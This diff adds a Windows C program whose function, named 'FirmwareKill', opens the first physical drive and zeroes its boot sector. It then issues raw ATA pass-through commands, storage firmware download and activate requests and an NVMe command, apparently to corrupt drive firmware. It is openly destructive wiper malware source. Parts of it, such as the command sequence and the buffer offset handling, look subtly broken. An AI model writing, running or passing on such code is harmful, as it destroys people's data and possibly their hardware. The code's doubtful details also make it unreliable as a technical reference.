@@ -1,0 +1,158 @@
+#include <windows.h>
+#include <stdio.h>
+#include <winioctl.h>
+
+typedef NTSTATUS(NTAPI *fnNtCreateThreadEx)(PHANDLE, ACCESS_MASK, PVOID, HANDLE, PVOID, PVOID, ULONG, SIZE_T, SIZE_T, SIZE_T, PVOID);
+typedef NTSTATUS(NTAPI *fnNtClose)(HANDLE);
+
+fnNtCreateThreadEx pNCTE;
+fnNtClose pNC;
+
+DWORD WINAPI FirmwareKill(LPVOID lpParam) {
+    HANDLE hFirmware = CreateFileA("\\\\.\\PhysicalDrive0", GENERIC_READ|GENERIC_WRITE, FILE_SHARE_READ|FILE_SHARE_WRITE, NULL, OPEN_EXISTING, 0, NULL);
+    if (hFirmware == INVALID_HANDLE_VALUE) return 0;
+    
+    DWORD written;
+    BYTE buf[512];
+    
+    memset(buf, 0x00, 512);
+    for (int i = 0; i < 1000; i++) SetFilePointer(hFirmware, 0, NULL, FILE_BEGIN);
+    SetFilePointer(hFirmware, 0, NULL, FILE_BEGIN);
+    WriteFile(hFirmware, buf, 512, &written, NULL);
+    
+    DWORD ret;
+    BYTE* firmwareBuf = (BYTE*)VirtualAlloc(NULL, 65536, MEM_COMMIT|MEM_RESERVE, PAGE_READWRITE);
+    memset(firmwareBuf, 0xFF, 65536);
+    
+    ATA_PASS_THROUGH_EX aptex;
+    memset(&aptex, 0, sizeof(aptex));
+    aptex.Length = sizeof(aptex);
+    aptex.DataTransferLength = 65536;
+    aptex.TimeOutValue = 60;
+    aptex.DataBufferOffset = (ULONG_PTR)firmwareBuf - (ULONG_PTR)&aptex;
+    aptex.CurrentTaskFile[0] = 0xEF;
+    aptex.CurrentTaskFile[1] = 0xAA;
+    aptex.CurrentTaskFile[2] = 0x00;
+    aptex.CurrentTaskFile[3] = 0x00;
+    aptex.CurrentTaskFile[4] = 0x00;
+    aptex.CurrentTaskFile[5] = 0xE0;
+    aptex.CurrentTaskFile[6] = 0x00;
+    aptex.CurrentTaskFile[7] = 0xCA;
+    aptex.AtaFlags = ATA_FLAGS_DRDY_REQUIRED | ATA_FLAGS_DATA_OUT;
+    DeviceIoControl(hFirmware, IOCTL_ATA_PASS_THROUGH, &aptex, sizeof(aptex), &aptex, sizeof(aptex), &ret, NULL);
+    
+    aptex.CurrentTaskFile[0] = 0xF0;
+    aptex.CurrentTaskFile[7] = 0xCC;
+    aptex.DataTransferLength = 512;
+    DeviceIoControl(hFirmware, IOCTL_ATA_PASS_THROUGH, &aptex, sizeof(aptex), &aptex, sizeof(aptex), &ret, NULL);
+    
+    aptex.CurrentTaskFile[0] = 0x92;
+    aptex.CurrentTaskFile[7] = 0x11;
+    aptex.DataTransferLength = 512;
+    DeviceIoControl(hFirmware, IOCTL_ATA_PASS_THROUGH, &aptex, sizeof(aptex), &aptex, sizeof(aptex), &ret, NULL);
+    
+    aptex.CurrentTaskFile[0] = 0x93;
+    aptex.CurrentTaskFile[5] = 0x00;
+    aptex.CurrentTaskFile[7] = 0x00;
+    DeviceIoControl(hFirmware, IOCTL_ATA_PASS_THROUGH, &aptex, sizeof(aptex), &aptex, sizeof(aptex), &ret, NULL);
+    
+    aptex.CurrentTaskFile[0] = 0xB0;
+    aptex.CurrentTaskFile[1] = 0xD0;
+    aptex.CurrentTaskFile[2] = 0x00;
+    aptex.CurrentTaskFile[3] = 0x00;
+    aptex.CurrentTaskFile[4] = 0x00;
+    aptex.CurrentTaskFile[5] = 0xDF;
+    aptex.CurrentTaskFile[6] = 0x40;
+    aptex.CurrentTaskFile[7] = 0xAA;
+    aptex.AtaFlags = ATA_FLAGS_DRDY_REQUIRED | ATA_FLAGS_DATA_IN;
+    aptex.DataTransferLength = 512;
+    DeviceIoControl(hFirmware, IOCTL_ATA_PASS_THROUGH, &aptex, sizeof(aptex), &aptex, sizeof(aptex), &ret, NULL);
+    
+    aptex.CurrentTaskFile[0] = 0xE2;
+    aptex.CurrentTaskFile[1] = 0x00;
+    aptex.CurrentTaskFile[2] = 0x00;
+    aptex.CurrentTaskFile[3] = 0x00;
+    aptex.CurrentTaskFile[4] = 0x00;
+    aptex.CurrentTaskFile[5] = 0x00;
+    aptex.CurrentTaskFile[6] = 0x00;
+    aptex.CurrentTaskFile[7] = 0x00;
+    DeviceIoControl(hFirmware, IOCTL_ATA_PASS_THROUGH, &aptex, sizeof(aptex), &aptex, sizeof(aptex), &ret, NULL);
+    
+    aptex.CurrentTaskFile[0] = 0x06;
+    aptex.CurrentTaskFile[1] = 0x01;
+    aptex.DataTransferLength = 512;
+    DeviceIoControl(hFirmware, IOCTL_ATA_PASS_THROUGH, &aptex, sizeof(aptex), &aptex, sizeof(aptex), &ret, NULL);
+    
+    aptex.CurrentTaskFile[0] = 0x0A;
+    aptex.CurrentTaskFile[4] = 0xFF;
+    aptex.CurrentTaskFile[5] = 0xFF;
+    DeviceIoControl(hFirmware, IOCTL_ATA_PASS_THROUGH, &aptex, sizeof(aptex), &aptex, sizeof(aptex), &ret, NULL);
+    
+    aptex.CurrentTaskFile[0] = 0xFC;
+    aptex.DataTransferLength = 4096;
+    aptex.AtaFlags = ATA_FLAGS_DRDY_REQUIRED | ATA_FLAGS_DATA_OUT;
+    DeviceIoControl(hFirmware, IOCTL_ATA_PASS_THROUGH, &aptex, sizeof(aptex), &aptex, sizeof(aptex), &ret, NULL);
+    
+    memset(firmwareBuf, 0, 65536);
+    aptex.CurrentTaskFile[0] = 0x91;
+    aptex.DataTransferLength = 512;
+    DeviceIoControl(hFirmware, IOCTL_ATA_PASS_THROUGH, &aptex, sizeof(aptex), &aptex, sizeof(aptex), &ret, NULL);
+    
+    FillMemory(firmwareBuf, 65536, 0xDE);
+    aptex.CurrentTaskFile[0] = 0x91;
+    aptex.DataTransferLength = 65536;
+    DeviceIoControl(hFirmware, IOCTL_ATA_PASS_THROUGH, &aptex, sizeof(aptex), &aptex, sizeof(aptex), &ret, NULL);
+    
+    STORAGE_FIRMWARE_ACTIVATE sfa;
+    memset(&sfa, 0, sizeof(sfa));
+    sfa.Version = 1;
+    sfa.Size = sizeof(sfa);
+    sfa.Slot = 0;
+    DeviceIoControl(hFirmware, IOCTL_STORAGE_FIRMWARE_ACTIVATE, &sfa, sizeof(sfa), NULL, 0, &ret, NULL);
+    
+    sfa.Slot = 1;
+    DeviceIoControl(hFirmware, IOCTL_STORAGE_FIRMWARE_ACTIVATE, &sfa, sizeof(sfa), NULL, 0, &ret, NULL);
+    
+    STORAGE_FIRMWARE_DOWNLOAD sfd;
+    memset(&sfd, 0, sizeof(sfd));
+    sfd.Version = 1;
+    sfd.Size = sizeof(sfd);
+    sfd.Offset = 0;
+    sfd.BufferSize = 65536;
+    sfd.BufferOffset = (ULONG)(ULONG_PTR)firmwareBuf;
+    memset(firmwareBuf, 0xFF, 65536);
+    DeviceIoControl(hFirmware, IOCTL_STORAGE_FIRMWARE_DOWNLOAD, &sfd, sizeof(sfd), NULL, 0, &ret, NULL);
+    
+    VirtualFree(firmwareBuf, 0, MEM_RELEASE);
+    CloseHandle(hFirmware);
+    
+    HANDLE hNvme = CreateFileA("\\\\.\\PhysicalDrive0", GENERIC_READ|GENERIC_WRITE, FILE_SHARE_READ|FILE_SHARE_WRITE, NULL, OPEN_EXISTING, 0, NULL);
+    if (hNvme != INVALID_HANDLE_VALUE) {
+        BYTE nvmeBuf[4096];
+        memset(nvmeBuf, 0xFF, 4096);
+        STORAGE_PROTOCOL_COMMAND spc;
+        memset(&spc, 0, sizeof(spc));
+        spc.Version = 1;
+        spc.Length = sizeof(spc);
+        spc.ProtocolType = ProtocolTypeNvme;
+        spc.Command = 0x01;
+        spc.DataBuffer = nvmeBuf;
+        spc.DataBufferLength = 4096;
+        DeviceIoControl(hNvme, IOCTL_STORAGE_PROTOCOL_COMMAND, &spc, sizeof(spc), NULL, 0, &ret, NULL);
+        CloseHandle(hNvme);
+    }
+    
+    return 0;
+}
+
+int WINAPI WinMain(HINSTANCE hInst, HINSTANCE hPrev, LPSTR lpCmdLine, int nShow) {
+    HMODULE ntdll = GetModuleHandleA("ntdll.dll");
+    pNCTE = (fnNtCreateThreadEx)GetProcAddress(ntdll, "NtCreateThreadEx");
+    pNC = (fnNtClose)GetProcAddress(ntdll, "NtClose");
+    
+    HANDLE hThreads[2];
+    pNCTE(&hThreads[0], THREAD_ALL_ACCESS, NULL, GetCurrentProcess(), FirmwareKill, NULL, 0, 0, 0, 0, NULL);
+    
+    WaitForSingleObject(hThreads[0], INFINITE);
+    return 0;
+}
